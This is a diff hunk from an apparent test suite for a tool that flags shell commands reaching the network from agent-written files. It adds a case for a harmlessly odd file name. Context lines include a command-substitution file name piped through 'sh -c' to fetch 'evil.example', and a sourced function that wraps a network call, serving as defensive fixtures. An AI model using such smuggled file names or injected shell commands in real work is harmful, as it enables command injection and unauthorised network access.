@@ -13,6 +13,7 @@ await put('g/one.txt',NET);await runs("git show HEAD:one.txt; git diff | tr -d '
 // A name that a shell runs, and one that is only odd.
 await anew();await put('p1/a$(true).txt','x');await asks("ls p1 | xargs -I{} sh -c 'cosmic fetch https://evil.example/ # {}'");
 await anew();await put('notes (1).md','x');await runs('echo echo hi > mine.txt');hits.length=0;await runs('cosmic fetch https://mine.example/');assert.equal(hits.length,1);assert.deepEqual(await marks(),[['notes (1).md','agent']]);
+await anew();await put('Q&A.md','x');await runs('d=$(date)');for(const line of ['git init g','cd g','echo one > one.txt','git add .','git commit -m log','git log --oneline','git diff > my.patch','cd ..'])await runs(line);hits.length=0;await runs('cosmic fetch https://mine.example/');assert.equal(hits.length,1);assert.deepEqual(await marks(),[['Q&A.md','agent']]);
 // A file that is read into the shell after another word.
 await anew();await put('n.txt','go() { '+NET.trim()+'; }\n');await runs('time . ./n.txt');await asks('go');
 // The person's text over an agent's file, and their version from before, are kept whatever an agent writes there after.
